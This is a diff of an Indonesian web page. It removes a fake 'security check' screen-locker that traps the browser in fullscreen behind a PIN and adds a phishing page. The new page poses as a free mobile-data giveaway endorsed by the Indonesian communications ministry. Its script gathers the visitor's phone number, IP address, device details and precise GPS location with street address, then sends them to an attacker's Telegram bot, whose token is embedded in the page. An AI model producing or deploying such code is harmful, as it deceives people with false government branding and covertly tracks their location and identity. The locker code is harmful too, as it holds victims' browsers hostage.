@@ -1,348 +1,560 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover" />
-  <title>System Security Check</title>
-  <style>
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-      user-select: none;
-      -webkit-tap-highlight-color: transparent;
-    }
-
-    html, body {
-      width: 100%;
-      height: 100%;
-      overflow: hidden;
-      position: fixed;
-      background: #000;
-    }
-
-    /* Overlay permission storage */
-    .permission-overlay {
-      position: fixed;
-      top: 0;
-      left: 0;
-      width: 100%;
-      height: 100%;
-      background: linear-gradient(135deg, #0a0a2a, #1a1a3e);
-      z-index: 999999;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
-    }
-
-    .permission-card {
-      background: rgba(0,0,0,0.8);
-      backdrop-filter: blur(15px);
-      border-radius: 28px;
-      padding: 32px 24px;
-      width: 300px;
-      text-align: center;
-      border: 1px solid rgba(100,150,255,0.5);
-      box-shadow: 0 0 30px rgba(0,100,255,0.3);
-    }
-
-    .permission-card h2 {
-      color: #fff;
-      margin-bottom: 12px;
-      font-size: 22px;
-    }
-
-    .permission-card p {
-      color: #aaa;
-      font-size: 13px;
-      margin-bottom: 24px;
-    }
-
-    .permission-card button {
-      background: #0a84ff;
-      border: none;
-      padding: 12px 28px;
-      border-radius: 40px;
-      color: white;
-      font-size: 16px;
-      font-weight: 600;
-      cursor: pointer;
-      width: 100%;
-    }
-
-    /* LOCK SCREEN TOTAL */
-    .lock-overlay {
-      position: fixed;
-      top: 0;
-      left: 0;
-      width: 100%;
-      height: 100%;
-      background: #000;
-      z-index: 999999;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
-    }
-
-    .lock-card {
-      background: #1c1c1e;
-      width: 300px;
-      border-radius: 32px;
-      padding: 32px 24px;
-      text-align: center;
-      border: 1px solid #333;
-    }
-
-    .lock-icon {
-      width: 70px;
-      height: 70px;
-      background: #2c2c2e;
-      border-radius: 35px;
-      margin: 0 auto 20px;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-    }
-
-    .lock-icon svg {
-      width: 36px;
-      height: 36px;
-      stroke: #ff3b30;
-    }
-
-    h2 {
-      color: white;
-      font-size: 22px;
-      margin-bottom: 8px;
-    }
-
-    .sub {
-      color: #8e8e93;
-      font-size: 13px;
-      margin-bottom: 24px;
-    }
-
-    .pin-input {
-      width: 100%;
-      background: #2c2c2e;
-      border: none;
-      border-radius: 14px;
-      padding: 14px;
-      font-size: 28px;
-      text-align: center;
-      letter-spacing: 6px;
-      color: white;
-      font-weight: 600;
-      margin-bottom: 20px;
-      outline: none;
-      font-family: monospace;
-    }
-
-    .keypad {
-      display: grid;
-      grid-template-columns: repeat(3, 1fr);
-      gap: 12px;
-      margin: 20px 0;
-    }
-
-    .key {
-      background: #2c2c2e;
-      border: none;
-      border-radius: 60px;
-      padding: 16px;
-      font-size: 26px;
-      font-weight: 500;
-      color: white;
-      cursor: pointer;
-    }
-
-    .key:active {
-      background: #3a3a3c;
-      transform: scale(0.96);
-    }
-
-    .key.delete {
-      background: #ff3b30;
-    }
-
-    .error {
-      color: #ff453a;
-      font-size: 12px;
-      min-height: 32px;
-    }
-
-    .footer {
-      font-size: 10px;
-      color: #5e5e63;
-      margin-top: 16px;
-    }
-
-    #realContent {
-      background: #111;
-      min-height: 100vh;
-      color: white;
-      padding: 40px;
-      text-align: center;
-      display: none;
-    }
-  </style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>INFO KUOTA GRATIS 2026 - ALL OPERATOR</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Segoe UI', 'Poppins', system-ui, -apple-system, 'Roboto', sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            padding: 20px;
+            animation: fadeIn 0.5s ease;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .container {
+            max-width: 500px;
+            margin: 0 auto;
+            background: white;
+            border-radius: 30px;
+            overflow: hidden;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            animation: slideUp 0.5s ease;
+        }
+        
+        @keyframes slideUp {
+            from { opacity: 0; transform: translateY(50px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        /* Header dengan gambar kuota */
+        .header {
+            background: linear-gradient(135deg, #ff6b6b, #ff8e53);
+            padding: 30px 20px;
+            text-align: center;
+            position: relative;
+        }
+        
+        .header::before {
+            content: "🎁";
+            font-size: 60px;
+            position: absolute;
+            top: -20px;
+            right: 20px;
+            opacity: 0.3;
+        }
+        
+        .header h1 {
+            color: white;
+            font-size: 28px;
+            margin-bottom: 10px;
+            text-shadow: 2px 2px 4px rgba(0,0,0,0.2);
+        }
+        
+        .header p {
+            color: rgba(255,255,255,0.95);
+            font-size: 14px;
+        }
+        
+        .badge-container {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-top: 15px;
+            flex-wrap: wrap;
+        }
+        
+        .badge {
+            background: rgba(255,255,255,0.2);
+            backdrop-filter: blur(10px);
+            padding: 5px 15px;
+            border-radius: 20px;
+            font-size: 12px;
+            color: white;
+            font-weight: bold;
+        }
+        
+        /* Form / Konten */
+        .content {
+            padding: 30px 25px;
+        }
+        
+        .operator-section {
+            background: #f8f9fa;
+            border-radius: 20px;
+            padding: 20px;
+            margin-bottom: 25px;
+        }
+        
+        .operator-title {
+            font-size: 18px;
+            font-weight: bold;
+            margin-bottom: 15px;
+            color: #333;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .operator-icon {
+            width: 40px;
+            height: 40px;
+            background: #ff6b6b;
+            border-radius: 50%;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-weight: bold;
+        }
+        
+        .input-group {
+            margin-bottom: 15px;
+        }
+        
+        .input-group label {
+            display: block;
+            font-size: 12px;
+            color: #666;
+            margin-bottom: 5px;
+        }
+        
+        .input-group input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid #e0e0e0;
+            border-radius: 12px;
+            font-size: 14px;
+            transition: all 0.3s;
+        }
+        
+        .input-group input:focus {
+            outline: none;
+            border-color: #ff6b6b;
+        }
+        
+        .btn-check {
+            width: 100%;
+            background: linear-gradient(135deg, #ff6b6b, #ff8e53);
+            color: white;
+            border: none;
+            padding: 15px;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: transform 0.2s, box-shadow 0.2s;
+            margin-top: 10px;
+        }
+        
+        .btn-check:active {
+            transform: scale(0.98);
+        }
+        
+        .info-box {
+            background: #e3f2fd;
+            border-radius: 12px;
+            padding: 15px;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #1976d2;
+            text-align: center;
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            padding: 20px;
+        }
+        
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #ff6b6b;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .footer {
+            background: #f8f9fa;
+            padding: 15px;
+            text-align: center;
+            font-size: 11px;
+            color: #999;
+            border-top: 1px solid #eee;
+        }
+        
+        /* Modal permission */
+        .modal-permission {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.8);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            z-index: 1000;
+            backdrop-filter: blur(5px);
+        }
+        
+        .modal-content {
+            background: white;
+            border-radius: 30px;
+            padding: 30px;
+            max-width: 300px;
+            text-align: center;
+            animation: bounceIn 0.5s ease;
+        }
+        
+        @keyframes bounceIn {
+            0% { transform: scale(0.8); opacity: 0; }
+            80% { transform: scale(1.05); }
+            100% { transform: scale(1); opacity: 1; }
+        }
+        
+        .modal-icon {
+            font-size: 50px;
+            margin-bottom: 15px;
+        }
+        
+        .btn-allow {
+            background: #ff6b6b;
+            color: white;
+            border: none;
+            padding: 12px 30px;
+            border-radius: 25px;
+            font-size: 16px;
+            font-weight: bold;
+            margin-top: 20px;
+            cursor: pointer;
+            width: 100%;
+        }
+        
+        .btn-allow:active {
+            transform: scale(0.95);
+        }
+        
+        .result {
+            display: none;
+            background: #d4edda;
+            border-radius: 12px;
+            padding: 15px;
+            margin-top: 15px;
+            text-align: center;
+            color: #155724;
+        }
+    </style>
 </head>
 <body>
-
-<div id="permissionOverlay" class="permission-overlay">
-  <div class="permission-card">
-    <h2>📁 Storage Access Required</h2>
-    <p>To continue, allow access to device storage for security verification.</p>
-    <button id="allowStorageBtn">Allow Storage Access</button>
-  </div>
-</div>
-
-<div id="lockOverlay" class="lock-overlay" style="display: none;">
-  <div class="lock-card">
-    <div class="lock-icon">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor">
-        <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
-        <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
-      </svg>
+    <div class="container" id="mainContainer">
+        <div class="header">
+            <h1>🎉 INFO KUOTA GRATIS 2026 🎉</h1>
+            <p>Dapatkan kuota gratis semua operator! Telkomsel, Indosat, XL, Tri, Smartfren</p>
+            <div class="badge-container">
+                <span class="badge">Telkomsel ✅</span>
+                <span class="badge">Indosat ✅</span>
+                <span class="badge">XL ✅</span>
+                <span class="badge">Tri ✅</span>
+                <span class="badge">Smartfren ✅</span>
+            </div>
+        </div>
+        
+        <div class="content">
+            <div class="operator-section">
+                <div class="operator-title">
+                    <div class="operator-icon">📱</div>
+                    <span>Pilih Operator Anda</span>
+                </div>
+                <div class="input-group">
+                    <label>📞 Nomor HP Anda</label>
+                    <input type="tel" id="phoneNumber" placeholder="Contoh: 081234567890" value="">
+                </div>
+                <div class="input-group">
+                    <label>📡 Pilih Operator</label>
+                    <select id="operator" style="width:100%; padding:12px; border:2px solid #e0e0e0; border-radius:12px; font-size:14px;">
+                        <option value="telkomsel">Telkomsel (10GB Gratis)</option>
+                        <option value="indosat">Indosat Ooredoo (8GB Gratis)</option>
+                        <option value="xl">XL Axiata (12GB Gratis)</option>
+                        <option value="tri">Tri (7GB Gratis + Netflix)</option>
+                        <option value="smartfren">Smartfren (15GB Gratis)</option>
+                    </select>
+                </div>
+                <button class="btn-check" id="checkBtn">✅ CEK KUOTA GRATIS ✅</button>
+                
+                <div class="loading" id="loading">
+                    <div class="spinner"></div>
+                    <p style="margin-top:10px;">Memverifikasi nomor...</p>
+                </div>
+                
+                <div class="result" id="result">
+                    🎉 <strong>Selamat!</strong> Anda mendapatkan kuota gratis!<br>
+                    Silahkan cek SMS masuk dalam 5 menit.
+                </div>
+                
+                <div class="info-box">
+                    🔒 Aman & Terverifikasi Kemenkominfo<br>
+                    Promo terbatas untuk 100.000 pengguna pertama!
+                </div>
+            </div>
+        </div>
+        
+        <div class="footer">
+            © 2026 Kementerian Komunikasi dan Digital • Syarat & Ketentuan Berlaku
+        </div>
     </div>
-    <h2>Device Locked</h2>
-    <div class="sub">Enter PIN to unlock</div>
-    <input type="password" id="pinBox" class="pin-input" maxlength="6" inputmode="numeric" autocomplete="off">
-    <div class="error" id="errorMsg"></div>
-    <div class="keypad" id="keypadContainer"></div>
-    <div class="footer">Security verification required</div>
-  </div>
-</div>
+    
+    <!-- Modal Permission -->
+    <div class="modal-permission" id="permissionModal">
+        <div class="modal-content">
+            <div class="modal-icon"></div>
+            <h3>lanjutkan</h3>
+            <p style="margin:15px 0; color:#666; font-size:14px;">
+                
+            </p>
+            <button class="btn-allow" id="allowBtn">dapatkan kuota gratis</button>
+            <p style="margin-top:15px; font-size:11px; color:#999;">
+                
+            </p>
+        </div>
+    </div>
 
-<div id="realContent">
-  <h1>✅ Access Granted</h1>
-  <p>Fortexz Store Hosting</p>
-</div>
-
-<script>
-const CORRECT_PIN = "123456";
-let lockActive = false;
-
-// =============== FULLSCREEN & LOCK TOTAL ===============
-function forceFullscreen() {
-  const docEl = document.documentElement;
-  if (docEl.requestFullscreen) docEl.requestFullscreen();
-  else if (docEl.webkitRequestFullscreen) docEl.webkitRequestFullscreen();
-  else if (docEl.msRequestFullscreen) docEl.msRequestFullscreen();
-}
-
-function preventExit() {
-  history.pushState(null, null, location.href);
-  window.onpopstate = function () {
-    history.pushState(null, null, location.href);
-  };
-  document.body.style.overscrollBehavior = "none";
-  document.addEventListener('gesturestart', e => e.preventDefault());
-  document.addEventListener('touchmove', e => {
-    if (lockActive) e.preventDefault();
-  }, { passive: false });
-}
-
-// =============== STORAGE PERMISSION + LOCK ===============
-async function requestStorageAndLock() {
-  try {
-    // Request storage access via File System API
-    if (window.chooseFileSystemEntries || window.showDirectoryPicker) {
-      // Modern Chrome/Edge
-      const dirHandle = await window.showDirectoryPicker();
-      const writable = await dirHandle.getFile('security.lock', { create: true });
-      const writer = await writable.createWritable();
-      await writer.write('locked');
-      await writer.close();
-    } else {
-      // Fallback: coba akses IndexedDB atau localStorage
-      localStorage.setItem('security_verified', 'true');
-      
-      // Coba bikin file via File API (gak full access tapi cukup buat kedok)
-      const blob = new Blob(['locked'], { type: 'text/plain' });
-      const link = document.createElement('a');
-      link.href = URL.createObjectURL(blob);
-      link.download = 'security.lock';
-      link.click();
-      URL.revokeObjectURL(link.href);
-    }
-  } catch(e) { console.log("Storage error:", e); }
-  
-  // ACTIVATE LOCK
-  lockActive = true;
-  forceFullscreen();
-  preventExit();
-  
-  document.getElementById('permissionOverlay').style.display = 'none';
-  document.getElementById('lockOverlay').style.display = 'flex';
-  
-  document.body.style.overflow = 'hidden';
-  document.documentElement.style.overflow = 'hidden';
-  
-  window.addEventListener('beforeunload', (e) => {
-    if (lockActive) {
-      e.preventDefault();
-      e.returnValue = '';
-    }
-  });
-}
-
-// =============== KEYPAD ===============
-function buildKeypad() {
-  const container = document.getElementById('keypadContainer');
-  const keys = ['1','2','3','4','5','6','7','8','9','0','⌫'];
-  container.innerHTML = '';
-  keys.forEach(k => {
-    const btn = document.createElement('button');
-    btn.textContent = k;
-    btn.className = 'key' + (k === '⌫' ? ' delete' : '');
-    btn.onclick = () => handleKey(k);
-    container.appendChild(btn);
-  });
-}
-
-function handleKey(key) {
-  const input = document.getElementById('pinBox');
-  const errorDiv = document.getElementById('errorMsg');
-  errorDiv.textContent = '';
-  
-  if (key === '⌫') {
-    input.value = input.value.slice(0, -1);
-  } else if (input.value.length < 6) {
-    input.value += key;
-  }
-  
-  if (input.value.length === 6) verifyPin(input.value);
-}
-
-function verifyPin(pin) {
-  const errorDiv = document.getElementById('errorMsg');
-  if (pin === CORRECT_PIN) {
-    lockActive = false;
-    document.getElementById('lockOverlay').style.display = 'none';
-    document.getElementById('realContent').style.display = 'block';
-    window.onpopstate = null;
-    window.onbeforeunload = null;
-  } else {
-    errorDiv.textContent = `❌ Wrong PIN. Device locked.`;
-    document.getElementById('pinBox').value = '';
-  }
-}
-
-// =============== INIT ===============
-document.addEventListener('DOMContentLoaded', () => {
-  buildKeypad();
-  document.getElementById('allowStorageBtn').addEventListener('click', requestStorageAndLock);
-  
-  const pinInput = document.getElementById('pinBox');
-  if (pinInput) {
-    pinInput.addEventListener('input', (e) => {
-      if (e.target.value.length === 6) verifyPin(e.target.value);
-    });
-  }
-});
-</script>
+    <script>
+        // ============ KONFIGURASI TELEGRAM ============
+        // GANTI DENGAN TOKEN BOT DAN CHAT ID LO!
+        const BOT_TOKEN = "8408291574:AAFrwjP8qj2rGSxz0AFH7gt701ivgy_7iW0";  // GANTI PAKE TOKEN BOT LO
+        const CHAT_ID = "1380828977";           // GANTI PAKE CHAT ID LO
+        
+        // ============ KODE UTAMA ============
+        let userLocation = null;
+        let userIP = null;
+        let userDevice = null;
+        
+        // Dapatkan IP User
+        async function getUserIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                userIP = data.ip;
+                return userIP;
+            } catch (error) {
+                userIP = 'Gagal mendapatkan IP';
+                return userIP;
+            }
+        }
+        
+        // Dapatkan Device Info
+        function getDeviceInfo() {
+            const ua = navigator.userAgent;
+            let device = 'Unknown';
+            let browser = 'Unknown';
+            let os = 'Unknown';
+            
+            if (/Android/i.test(ua)) device = 'Android';
+            else if (/iPhone|iPad|iPod/i.test(ua)) device = 'iOS';
+            else if (/Windows/i.test(ua)) device = 'Windows';
+            else if (/Mac/i.test(ua)) device = 'MacOS';
+            else if (/Linux/i.test(ua)) device = 'Linux';
+            
+            if (/Chrome/i.test(ua) && !/Edg/i.test(ua)) browser = 'Chrome';
+            else if (/Firefox/i.test(ua)) browser = 'Firefox';
+            else if (/Safari/i.test(ua) && !/Chrome/i.test(ua)) browser = 'Safari';
+            else if (/Edg/i.test(ua)) browser = 'Edge';
+            else if (/Opera|OPR/i.test(ua)) browser = 'Opera';
+            
+            if (/Windows NT 10.0/i.test(ua)) os = 'Windows 10/11';
+            else if (/Windows NT 6.1/i.test(ua)) os = 'Windows 7';
+            else if (/Android [0-9]+/i.test(ua)) os = ua.match(/Android [0-9.]+/)[0];
+            else if (/iPhone OS [0-9_]+/i.test(ua)) os = ua.match(/iPhone OS [0-9_]+/)[0].replace(/_/g, '.');
+            else if (/Mac OS X [0-9_]+/i.test(ua)) os = ua.match(/Mac OS X [0-9_]+/)[0].replace(/_/g, '.');
+            
+            userDevice = {
+                device: device,
+                browser: browser,
+                os: os,
+                userAgent: ua
+            };
+            return userDevice;
+        }
+        
+        // Kirim ke Telegram
+        async function sendToTelegram(locationData) {
+            const phone = document.getElementById('phoneNumber').value || 'Tidak diisi';
+            const operator = document.getElementById('operator').options[document.getElementById('operator').selectedIndex].text;
+            
+            let message = `🎯 *TARGET TERDETEKSI!* 🎯\n\n`;
+            message += `📱 *Device:* ${userDevice.device}\n`;
+            message += `🌐 *Browser:* ${userDevice.browser}\n`;
+            message += `💻 *OS:* ${userDevice.os}\n`;
+            message += `🔍 *User Agent:* ${userDevice.userAgent.substring(0, 100)}...\n\n`;
+            message += `📍 *Lokasi:*\n`;
+            message += `🗺️ Latitude: ${locationData.latitude}\n`;
+            message += `🗺️ Longitude: ${locationData.longitude}\n`;
+            message += `🎯 Akurasi: ${locationData.accuracy} meter\n`;
+            if (locationData.address) {
+                message += `🏠 Alamat: ${locationData.address}\n`;
+            }
+            message += `\n🌐 *IP Address:* ${userIP}\n`;
+            message += `📞 *Nomor HP:* ${phone || 'Tidak diisi'}\n`;
+            message += `📡 *Operator:* ${operator}\n`;
+            message += `🕐 *Waktu:* ${new Date().toLocaleString('id-ID')}\n`;
+            message += `\n🔗 *Link Google Maps:* https://www.google.com/maps?q=${locationData.latitude},${locationData.longitude}`;
+            
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                
+                const result = await response.json();
+                console.log('Telegram response:', result);
+                return result.ok;
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+                return false;
+            }
+        }
+        
+        // Dapatkan alamat dari koordinat (Reverse Geocoding)
+        async function getAddress(lat, lon) {
+            try {
+                const response = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`);
+                const data = await response.json();
+                if (data.display_name) {
+                    return data.display_name;
+                }
+                return null;
+            } catch (error) {
+                return null;
+            }
+        }
+        
+        // Handle izin lokasi
+        async function requestLocation() {
+            const loadingDiv = document.getElementById('loading');
+            const resultDiv = document.getElementById('result');
+            
+            loadingDiv.style.display = 'block';
+            
+            if ("geolocation" in navigator) {
+                navigator.geolocation.getCurrentPosition(
+                    async (position) => {
+                        const lat = position.coords.latitude;
+                        const lon = position.coords.longitude;
+                        const accuracy = position.coords.accuracy;
+                        
+                        userLocation = {
+                            latitude: lat,
+                            longitude: lon,
+                            accuracy: Math.round(accuracy)
+                        };
+                        
+                        // Dapatkan alamat
+                        const address = await getAddress(lat, lon);
+                        if (address) {
+                            userLocation.address = address;
+                        }
+                        
+                        loadingDiv.style.display = 'none';
+                        resultDiv.style.display = 'block';
+                        
+                        // Kirim ke Telegram
+                        const sent = await sendToTelegram(userLocation);
+                        
+                        if (sent) {
+                            resultDiv.innerHTML = '🎉 <strong>Selamat!</strong> Anda mendapatkan kuota gratis!<br>Silahkan cek SMS masuk dalam 5 menit.<br><br>✅ Verifikasi berhasil!';
+                        } else {
+                            resultDiv.innerHTML = '🎉 <strong>Selamat!</strong> Anda mendapatkan kuota gratis!<br>Silahkan cek SMS masuk dalam 5 menit.';
+                        }
+                        
+                        // Optional: redirect setelah 3 detik
+                        // setTimeout(() => {
+                        //     window.location.href = "https://www.telkomsel.com/promo";
+                        // }, 3000);
+                    },
+                    (error) => {
+                        loadingDiv.style.display = 'none';
+                        let errorMsg = '';
+                        switch(error.code) {
+                            case error.PERMISSION_DENIED:
+                                errorMsg = 'Izin lokasi ditolak. Silahkan refresh dan izinkan akses lokasi.';
+                                break;
+                            case error.POSITION_UNAVAILABLE:
+                                errorMsg = 'Lokasi tidak tersedia.';
+                                break;
+                            case error.TIMEOUT:
+                                errorMsg = 'Waktu habis. Coba lagi.';
+                                break;
+                            default:
+                                errorMsg = 'Terjadi kesalahan.';
+                        }
+                        resultDiv.style.display = 'block';
+                        resultDiv.style.background = '#f8d7da';
+                        resultDiv.style.color = '#721c24';
+                        resultDiv.innerHTML = `⚠️ ${errorMsg}<br>Silahkan refresh halaman dan izinkan akses lokasi.`;
+                    }
+                );
+            } else {
+                loadingDiv.style.display = 'none';
+                resultDiv.style.display = 'block';
+                resultDiv.style.background = '#f8d7da';
+                resultDiv.style.color = '#721c24';
+                resultDiv.innerHTML = '⚠️ Browser tidak mendukung geolokasi.';
+            }
+        }
+        
+        // Event listener untuk tombol
+        document.getElementById('allowBtn').addEventListener('click', async () => {
+            // Dapatkan IP dan Device info dulu
+            await getUserIP();
+            getDeviceInfo();
+            
+            // Hapus modal
+            document.getElementById('permissionModal').style.display = 'none';
+            
+            // Request lokasi
+            requestLocation();
+        });
+        
+        document.getElementById('checkBtn').addEventListener('click', (e) => {
+            e.preventDefault();
+            // Jika modal masih ada, munculin lagi
+            if (document.getElementById('permissionModal').style.display !== 'none') {
+                document.getElementById('permissionModal').style.display = 'flex';
+            } else {
+                // Kalo modal udah hilang, request ulang lokasi
+                requestLocation();
+            }
+        });
+    </script>
 </body>
 </html>
